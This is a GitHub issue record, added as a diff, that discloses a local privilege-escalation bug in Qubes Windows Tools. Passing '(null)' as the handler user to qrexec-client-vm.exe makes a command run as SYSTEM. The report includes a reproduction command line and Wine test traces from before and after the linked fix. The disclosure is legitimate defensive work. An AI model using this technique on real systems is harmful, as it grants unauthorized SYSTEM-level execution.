@@ -1,0 +1,51 @@
+{
+ "__typename": "Issue",
+ "number": 11362,
+ "title": "Qubes Windows Tools: any local Windows user can request a SYSTEM handler via qrexec-client-vm [bug:low]",
+ "body": "### Qubes OS release\n\nQubes OS 4.3, Qubes Windows Tools (`qubes-core-agent-windows` `main` `02d51a1` and `qubes-windows-utils` `main` `4bc6beb`).\n\n### Brief summary\n\nInside a Windows qube with Qubes Windows Tools installed, a standard (non-admin) Windows user can ask `qrexec-agent` to run a local service handler as `SYSTEM`. `qrexec-client-vm.exe` lets the caller specify the account that runs the local side of a qrexec call, where `(null)` means `qrexec-wrapper.exe`'s own account (`SYSTEM`). The `qrexec_trigger` named pipe accepts connections from Everyone and trusts that field.\n\nQubes OS does not treat separate Windows accounts inside a single Windows qube as a security boundary, so this is an intra-qube privilege boundary issue rather than a cross-qube attack.\n\n### Steps to reproduce\n\nAs a standard user in the Windows qube, from `cmd.exe` in the Qubes Windows Tools `bin` directory (`^` escapes `|` and `>`):\n\n```\nqrexec-client-vm.exe dom0^|qubes.NotifyTools^|(null)^|C:\\Windows\\System32\\cmd.exe /c whoami ^> C:\\Users\\Public\\who.txt\ntimeout /t 2 >nul\ntype C:\\Users\\Public\\who.txt\n```\n\n### Expected behavior\n\nThe local command runs as the calling Windows account, or the request is refused.\n\n### Actual behavior\n\n`qrexec-agent` forwards `(null)`, dom0 allows `qubes.NotifyTools` by default, and `qrexec-wrapper.exe` (`exec.c:142-166`) treats `(null)` (`userName == NULL`) as running under its own `SYSTEM` token.\n\nWe verified the pipe-token capture and user-rewriting logic by running `qrexec-client-vm.exe` against `qrexec-agent`'s pipe-server functions under Wine 10.0 (which runs all processes under a single account); the `SYSTEM` token duplication step in `qrexec-wrapper.exe` was verified by code inspection rather than in a multi-user Windows qube.\n\n### Additional information\n\nPRs: QubesOS/qubes-windows-utils#11 and QubesOS/qubes-core-agent-windows#19\n\nThe Wine run used Win64 binaries built with mingw-w64 from current `main` and from the fix branches. No live Windows HVM was run. Result lines for a standard client asking for handler user `(null)` (Wine's single account is `root`).\n\nBefore:\n\n```text\n[agent] would start as its own account (SYSTEM in a real install): qrexec-wrapper.exe 0|513|(null)|7|C:\\Windows\\System32\\cmd.exe /c whoami\n[result] handler user field: '(null)' -> qrexec-wrapper runs the local command as SYSTEM\n```\n\nWith the fix:\n\n```text\n[agent] would start as its own account (SYSTEM in a real install): qrexec-wrapper.exe 0|513|root|7|C:\\Windows\\System32\\cmd.exe /c whoami\n[result] handler user field: 'root' -> qrexec-wrapper runs the local command as that user\n```\n\nFull traces (verbatim; only lab host names removed):\n\n<details><summary>Before: qrexec_trigger pipe client code under Wine 10.0</summary>\n\n```text\n===== qrexec_trigger pipe -> qrexec-agent pipe client code (pre) =====\n--- local client asks for handler user '(null)'\n    [agent] process account: root\n    [agent] listening on \\\\.\\pipe\\qrexec_trigger (Everyone may connect)\n    [client] \"C:\\qwt-test\\qrexec-client-vm.exe\" dom0|qubes.NotifyTools|(null)|C:\\Windows\\System32\\cmd.exe /c whoami\n    [client] exit code 0\n    [dom0 vchan] agent sent message 0x210 (trigger_service_params), 128 bytes\n    [dom0] MSG_TRIGGER_SERVICE: target 'dom0', service 'qubes.NotifyTools', request id '0'\n    [dom0] policy allows the call, sending MSG_SERVICE_CONNECT\n    [agent] HandleServiceConnect -> 0\n    [agent] would start as its own account (SYSTEM in a real install): qrexec-wrapper.exe 0|513|(null)|7|C:\\Windows\\System32\\cmd.exe /c whoami\n    [result] handler user field: '(null)' -> qrexec-wrapper runs the local command as SYSTEM\n    [20261210.114030.113-304-W] QpsReaderThread: [1] read failed\n--- local client asks for handler user 'Administrator'\n    [agent] process account: root\n    [agent] listening on \\\\.\\pipe\\qrexec_trigger (Everyone may connect)\n    [client] \"C:\\qwt-test\\qrexec-client-vm.exe\" dom0|qubes.NotifyTools|Administrator|C:\\Windows\\System32\\cmd.exe /c whoami\n    [client] exit code 0\n    [dom0 vchan] agent sent message 0x210 (trigger_service_params), 128 bytes\n    [dom0] MSG_TRIGGER_SERVICE: target 'dom0', service 'qubes.NotifyTools', request id '0'\n    [dom0] policy allows the call, sending MSG_SERVICE_CONNECT\n    [agent] HandleServiceConnect -> 0\n    [agent] would start as its own account (SYSTEM in a real install): qrexec-wrapper.exe 0|513|Administrator|7|C:\\Windows\\System32\\cmd.exe /c whoami\n    [result] handler user field: 'Administrator' -> qrexec-wrapper runs the local command as that user\n    [20261210.114032.595-304-W] QpsReaderThread: [1] read failed\n--- local client asks for handler user 'root'\n    [agent] process account: root\n    [agent] listening on \\\\.\\pipe\\qrexec_trigger (Everyone may connect)\n    [client] \"C:\\qwt-test\\qrexec-client-vm.exe\" dom0|qubes.NotifyTools|root|C:\\Windows\\System32\\cmd.exe /c whoami\n    [client] exit code 0\n    [dom0 vchan] agent sent message 0x210 (trigger_service_params), 128 bytes\n    [dom0] MSG_TRIGGER_SERVICE: target 'dom0', service 'qubes.NotifyTools', request id '0'\n    [dom0] policy allows the call, sending MSG_SERVICE_CONNECT\n    [agent] HandleServiceConnect -> 0\n    [agent] would start as its own account (SYSTEM in a real install): qrexec-wrapper.exe 0|513|root|7|C:\\Windows\\System32\\cmd.exe /c whoami\n    [result] handler user field: 'root' -> qrexec-wrapper runs the local command as that user\n    [20261210.114035.045-296-W] QpsReaderThread: [1] read failed\n```\n\n(Excerpt: lines before `===== qrexec_trigger pipe -> qrexec-agent pipe client code (pre)` and lines from `--- [2] POST-FIX` on are omitted here; they are in the full file.)\n\nFull file: https://github.com/faycalbaklouti/qubes-os-security-lab/blob/d99ad3fbd31c8735d513987f80ec8c77890721b6/traces/49-wine10-win64-qwt-openurl-openinvm-pipe-and-gui.txt\n\n</details>\n\n<details><summary>After: fix branches</summary>\n\nThis post-fix run tested an earlier version of the fix; the linked PR has changed since.\n\n```text\n===== qrexec_trigger pipe -> qrexec-agent pipe client code (post) =====\n--- local client asks for handler user '(null)'\n    [agent] process account: root\n    [agent] listening on \\\\.\\pipe\\qrexec_trigger (Everyone may connect)\n    [client] \"C:\\qwt-test\\qrexec-client-vm.exe\" dom0|qubes.NotifyTools|(null)|C:\\Windows\\System32\\cmd.exe /c whoami\n    [client] exit code 0\n    [dom0 vchan] agent sent message 0x210 (trigger_service_params), 128 bytes\n    [dom0] MSG_TRIGGER_SERVICE: target 'dom0', service 'qubes.NotifyTools', request id '0'\n    [dom0] policy allows the call, sending MSG_SERVICE_CONNECT\n    [agent] HandleServiceConnect -> 0\n    [agent] would start as its own account (SYSTEM in a real install): qrexec-wrapper.exe 0|513|root|7|C:\\Windows\\System32\\cmd.exe /c whoami\n    [result] handler user field: 'root' -> qrexec-wrapper runs the local command as that user\n    [20261210.114228.371-304-W] QpsReaderThread: [1] read failed\n--- local client asks for handler user 'Administrator'\n    [agent] process account: root\n    [agent] listening on \\\\.\\pipe\\qrexec_trigger (Everyone may connect)\n    [client] \"C:\\qwt-test\\qrexec-client-vm.exe\" dom0|qubes.NotifyTools|Administrator|C:\\Windows\\System32\\cmd.exe /c whoami\n    [client] exit code 0\n    [dom0 vchan] agent sent message 0x210 (trigger_service_params), 128 bytes\n    [dom0] MSG_TRIGGER_SERVICE: target 'dom0', service 'qubes.NotifyTools', request id '0'\n    [dom0] policy allows the call, sending MSG_SERVICE_CONNECT\n    [agent] HandleServiceConnect -> 0\n    [agent] would start as its own account (SYSTEM in a real install): qrexec-wrapper.exe 0|513|root|7|C:\\Windows\\System32\\cmd.exe /c whoami\n    [result] handler user field: 'root' -> qrexec-wrapper runs the local command as that user\n    [20261210.114230.672-300-W] QpsReaderThread: [1] read failed\n--- local client asks for handler user 'root'\n    [agent] process account: root\n    [agent] listening on \\\\.\\pipe\\qrexec_trigger (Everyone may connect)\n    [client] \"C:\\qwt-test\\qrexec-client-vm.exe\" dom0|qubes.NotifyTools|root|C:\\Windows\\System32\\cmd.exe /c whoami\n    [client] exit code 0\n    [dom0 vchan] agent sent message 0x210 (trigger_service_params), 128 bytes\n    [dom0] MSG_TRIGGER_SERVICE: target 'dom0', service 'qubes.NotifyTools', request id '0'\n    [dom0] policy allows the call, sending MSG_SERVICE_CONNECT\n    [agent] HandleServiceConnect -> 0\n    [agent] would start as its own account (SYSTEM in a real install): qrexec-wrapper.exe 0|513|root|7|C:\\Windows\\System32\\cmd.exe /c whoami\n    [result] handler user field: 'root' -> qrexec-wrapper runs the local command as that user\n    [20261210.114233.124-300-W] QpsReaderThread: [1] read failed\n```\n\n(Excerpt: lines before `===== qrexec_trigger pipe -> qrexec-agent pipe client code (post)` and lines from `--- [3] PRE-FIX` on are omitted here; they are in the full file.)\n\nFull file: https://github.com/faycalbaklouti/qubes-os-security-lab/blob/d99ad3fbd31c8735d513987f80ec8c77890721b6/traces/49-wine10-win64-qwt-openurl-openinvm-pipe-and-gui.txt\n\n</details>\n\nWritten with AI assistance.\n",
+ "state": "OPEN",
+ "createdAt": "2026-12-10T11:49:29Z",
+ "updatedAt": "2026-12-13T00:19:18Z",
+ "url": "https://github.com/QubesOS/qubes-issues/issues/11362",
+ "author": {
+  "login": "faycalbaklouti"
+ },
+ "labels": {
+  "nodes": [
+   {
+    "name": "C: windows-tools"
+   },
+   {
+    "name": "P: minor"
+   },
+   {
+    "name": "needs diagnosis"
+   },
+   {
+    "name": "pr submitted"
+   },
+   {
+    "name": "affects-4.3"
+   }
+  ]
+ },
+ "comments": {
+  "nodes": []
+ },
+ "timelineItems": {
+  "nodes": [
+   {
+    "source": {
+     "url": "https://github.com/QubesOS/qubes-windows-utils/pull/11",
+     "state": "OPEN"
+    }
+   },
+   {
+    "source": {
+     "url": "https://github.com/QubesOS/qubes-core-agent-windows/pull/19",
+     "state": "OPEN"
+    }
+   }
+  ]
+ }
+}
